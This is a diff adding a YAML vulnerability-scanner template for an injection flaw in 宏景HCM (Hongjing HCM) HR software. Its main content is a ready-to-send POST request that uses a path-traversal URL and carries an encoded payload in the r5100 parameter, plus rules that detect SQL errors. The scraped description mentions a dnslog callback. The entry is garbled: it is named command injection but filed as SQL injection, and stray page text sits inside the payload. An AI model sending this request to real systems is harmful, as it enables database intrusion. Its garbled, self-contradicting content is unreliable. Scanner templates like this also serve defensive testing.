@@ -1,0 +1,121 @@
+Id:
+VulnIde: 'vuln-Tss-4758'
+Name: '宏景HCM人力资源管理系统 命令注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/templates/index/hcmlogon.jsp/../../../train/resource/course/showmedia.jsp'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Cookie: JSESSIONID=7F36E0938022B2D99B41758F9DCFB411
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      a_code=~38oOzZ~35~34xlkIPAATTP~33HJDPAATTP&r5100=yPAATTP~32HJFPAATTPWxNwdUs~31jS~32xwNMFBjhUQYzFHKywODErw~36wzjTCBK~35XsP~35YTVrEO~30UhjcSabpIMknQIgB~34GTSL~32DlilYO~38tQPAATTP~32HJBPAATTP~31~34q~35E~39hsZDAgJHR~33wzsSy~30UX~35sLE~39ReAJbSR~37iGUikwVRFNAFad~32~33NmnPAATTP~32HJFPAATTPdEhUNKE~31goNxGbCjWCXOPAATTP~32HJBPAATTP~36Cus~34gyljjPAATTP~32HJBPAATTP~37PAATTP~32HJFPAATTPF~31KTVSCgFmsTPAATTP~32HJFPAATTPHfPAATTP~32HJFPAATTPUbHn~36Y~33~33D~37VpGWKXK~39aYz~37U~34sUNzoPAATTP~32HJFPAATTP~38JEnWyy~30aYY~34JpsWjCVCV~35WZtN~32sPAATTP~32HJFPAATTPZsN
+      2.成功收到响应
+      收起
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】宏景HCM人力资源管理系统 命令注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E宏景HCM人力资源管理系统 命令注入漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u5b8f\u666fHCM\u4eba\u529b\u8d44\u6e90\u7ba1\u7406\u7cfb\u7edf\u547d\u4ee4\u6ce8\u5165\u6f0f\u6d1e.docx" title="宏景HCM人力资源管理系统 命令注入漏洞.docx"%3E宏景HCM人力资源管理系统 命令注入漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  1、在train/resource/course/showmedia.jsp文件中存在参数直接拼接，导致SQL注入漏洞。
+  R5100参数拼接时没有做限制，导致漏洞产生。
+  收起
+  漏洞利用与分析
+  1.发送如下请求包，向dnslog发起请求
+                  POST /templates/index/hcmlogon.jsp/../../../train/resource/course/showmedia.jsp HTTP/1.1
+                  Host: 192.168.80.191
+                  Upgrade-Insecure-Requests: 1
+                  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.0.0 Safari/537.36
+                  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+                  Accept-Encoding: gzip, deflate
+                  Accept-Language: zh-CN,zh;q=0.9
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-5629）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105629
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏景HCM人力资源管理系统 命令注入漏洞
+    Description: |
+      【语料描述】宏景HCM人力资源管理系统 命令注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E宏景HCM人力资源管理系统 命令注入漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u5b8f\u666fHCM\u4eba\u529b\u8d44\u6e90\u7ba1\u7406\u7cfb\u7edf\u547d\u4ee4\u6ce8\u5165\u6f0f\u6d1e.docx" title="宏景HCM人力资源管理系统 命令注入漏洞.docx"%3E宏景HCM人力资源管理系统 命令注入漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      1、在train/resource/course/showmedia.jsp文件中存在参数直接拼接，导致SQL注入漏洞。
+      R5100参数拼接时没有做限制，导致漏洞产生。
+      收起
+      漏洞利用与分析
+      1.发送如下请求包，向dnslog发起请求
+                      POST /templates/index/hcmlogon.jsp/../../../train/resource/course/showmedia.jsp HTTP/1.1
+                      Host: 192.168.80.191
+                      Upgrade-Insecure-Requests: 1
+                      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.0.0 Safari/537.36
+                      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+                      Accept-Encoding: gzip, deflate
+                      Accept-Language: zh-CN,zh;q=0.9
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-5629）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-5629)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-5629). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
